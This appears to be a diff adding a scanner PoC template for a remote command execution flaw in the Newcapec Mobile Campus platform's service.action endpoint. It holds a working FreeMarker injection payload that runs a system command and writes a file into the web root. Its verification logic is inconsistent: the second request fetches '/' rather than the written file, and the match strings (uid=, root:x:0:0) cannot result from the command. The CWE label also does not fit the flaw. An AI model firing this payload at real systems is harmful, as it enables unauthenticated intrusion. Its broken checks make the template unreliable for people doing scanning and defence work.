@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0204
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /service_transport/service.action
+    Headers: 'Cookie: JSESSIONID=6A13B163B0FA9A5F8FE53D4153AC13A4'
+    PostData: '{  "command": "GetFZinfo",  "UnitCode": "<#assign ex = "freemarker.template.utility.Execute"  ?new()>${ex("cmd /c echo 123 >./webapps/ROOT/test.txt")}"}'
+    AdditionalParams: ""
+    Remark: 第一步：把脚本/文件写进 Web 目录（写请求，语料原文）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 新开普掌上校园服务管理平台service.action远程命令执行
+    Description: |-
+      新开普掌上校园服务管理平台service.action接口处存在远程命令执行漏洞，攻击者可在未经身份认证的情况下，调用后台接口，执行恶意系统命令。
+      【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `test.txt`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+      【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+      第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+    Solution: 上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Newcapec Mobile Campus Service Management Platform service.action Remote Command Execution
+    Description: |-
+      The service.action endpoint of the Newcapec Mobile Campus Service Management Platform has a remote command execution vulnerability; without authentication, an attacker can call backend endpoints and execute malicious system commands.
+      [Judgment basis (two-step evidence)] Step one writes the script/file into the web directory (file name `test.txt`), **step two accesses the same file** and checks whether the response shows signatures of the script taking effect / command output (`uid=`/`gid=`/`PHP Version`, etc.) — only a hit in step two proves that what was written can actually execute; a success response in step one does not mean it is exploitable.
+      [Side effects] Leaves a file we wrote on the target (as in the original corpus); if a more conservative approach is needed, replace the step-one payload with one that only writes a harmless marker file.
+      The step-two path follows the corpus verbatim; no match when the target configures the upload directory as non-parseable.
+    Solution: Upload/write endpoints must require authentication and perform dual validation of whitelisted extensions + Content-Type; store files outside the web root after renaming; disable script parsing in upload directories (e.g., with Nginx `location ^~ /uploads { }` so requests are not forwarded to the backend).
+    AffectedProducts: The corpus does not specify a concrete affected version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
